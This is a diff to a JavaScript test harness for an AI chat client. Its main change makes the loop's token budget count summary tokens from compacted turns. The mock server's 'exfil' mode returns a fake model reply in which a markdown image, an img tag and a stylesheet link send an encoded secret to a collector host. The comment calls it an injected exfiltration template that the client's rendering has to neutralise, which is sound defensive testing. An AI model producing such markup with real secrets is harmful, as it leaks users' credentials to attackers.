@@ -42,7 +42,7 @@ let searchFallback=false; // /api/web/search answers as a public-Google hop afte
 let automationFixture=null; // null keeps the unknown-path {} reply for the header feature probes
 let loopFixture=null;
 const headerState='["openAnalytics","openDeliveries","openSchedules"].filter(id=>!document.getElementById(id).hidden).join()';
-const sessions = new Map(); const requests=[]; let sequence=0, mode='normal', tokens=2;
+const sessions = new Map(); const requests=[]; let sequence=0, mode='normal', tokens=2, summaryTokens=0;
 let browseJob=null,browseJobsUnsupported=false;
 const BROWSE_SHA='0c660580e53fdf0cfad3d0c05fb1b250813afb0c574f412ebe6c41c5c7790b3b';
 let memoryEnabled=false, structuredOpen=true;
@@ -342,15 +342,15 @@ const server=createServer(async(req,res)=>{
    const split=first.indexOf(Buffer.from('é'))+1;
    res.write(first.subarray(0,split));
    setTimeout(()=>res.write(first.subarray(split)),20).unref();
-   setTimeout(()=>res.end('data: '+JSON.stringify(fail?{type:'error',error:{detail:{code:'HARNESS_LLM_ERROR',message:'stream failure',details:{}}},headers:[]}:{type:'done',data:{reply:'STREAM_COMPLETE',session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:2},tally:{total:3}}})+'\n\n'),500).unref();
+   setTimeout(()=>res.end('data: '+JSON.stringify(fail?{type:'error',error:{detail:{code:'HARNESS_LLM_ERROR',message:'stream failure',details:{}}},headers:[]}:{type:'done',data:{reply:'STREAM_COMPLETE',session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:2},known_completion_tokens:2,tally:{total:3}}})+'\n\n'),500).unref();
    return;
   }
-  if(mode==='delay'){setTimeout(()=>reply({reply:'LATE_OLD_REPLY',session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:2},tally:{total:3}}),500).unref();return;}
+  if(mode==='delay'){setTimeout(()=>reply({reply:'LATE_OLD_REPLY',session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:2},known_completion_tokens:2,tally:{total:3}}),500).unref();return;}
   if(mode==='rate'){reply({detail:{code:'LOOP_RATE_LIMIT',message:'rate fixture'}},429);return;}
   if(mode==='failure'){reply({detail:{code:'HARNESS_LLM_ERROR',message:'failure fixture'}},502);return;}
   // The filled-in form of an injected exfiltration template (#901): yara-gate passes it, so rendering must make it inert.
-  if(mode==='exfil'){reply({reply:'EXFIL_REPLY Here is your summary. ![a]('+collectorBase+'/md.png?d=c2stbGl2ZS1zZWNyZXQ) <img src="'+collectorBase+'/raw.png?d=secret"> <link rel="stylesheet" href="'+collectorBase+'/raw.css">',session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:2},tally:{total:3}});return;}
-  const chat={reply:mode==='done'?'GOAL_DONE':mode==='repeat'?'same':'reply '+requests.length,session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:tokens},tally:{total:tokens}};
+  if(mode==='exfil'){reply({reply:'EXFIL_REPLY Here is your summary. ![a]('+collectorBase+'/md.png?d=c2stbGl2ZS1zZWNyZXQ) <img src="'+collectorBase+'/raw.png?d=secret"> <link rel="stylesheet" href="'+collectorBase+'/raw.css">',session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:2},known_completion_tokens:2,tally:{total:3}});return;}
+  const chat={reply:mode==='done'?'GOAL_DONE':mode==='repeat'?'same':'reply '+requests.length,session_id:body.session_id,model:'mock',usage:{prompt_tokens:1,completion_tokens:tokens},known_completion_tokens:tokens+summaryTokens,tally:{total:tokens}};
   if(sessions.has(body.session_id)) {
    const s=sessions.get(body.session_id); s.tokens.total+=1+tokens; chat.tally={...s.tokens};
   }
@@ -1015,6 +1015,8 @@ try {
  mode='repeat';await send('/loop 3');await send('/loop');assert.equal(await evaluate('loopState'),null);
  mode='done';await send('/loop');assert.equal(await evaluate('loopState'),null);assert.ok(await evaluate('document.getElementById("stream").innerText.includes("unverified")'));
  mode='normal';tokens=999999;await evaluate('MAX_LOOP_TOTAL_COMPLETION_TOKENS = 1000');await send('/loop');assert.equal(await evaluate('loopState'),null);await evaluate('MAX_LOOP_TOTAL_COMPLETION_TOKENS = 0');tokens=2;
+ // A compacted turn's summary counts toward the budget: 2 reply + 999 summary tokens reach 1000.
+ summaryTokens=999;await evaluate('MAX_LOOP_TOTAL_COMPLETION_TOKENS = 1000');await send('/loop');assert.equal(await evaluate('loopState'),null,'the loop budget charges known_completion_tokens');await evaluate('MAX_LOOP_TOTAL_COMPLETION_TOKENS = 0');summaryTokens=0;
  mode='rate';await send('/loop');assert.equal(await evaluate('loopState'),null);
  mode='failure';await send('/loop');await send('/loop');assert.equal(await evaluate('loopState'),null);
  mode='delay';const generation=send('/loop');await until('!!inflightChat');
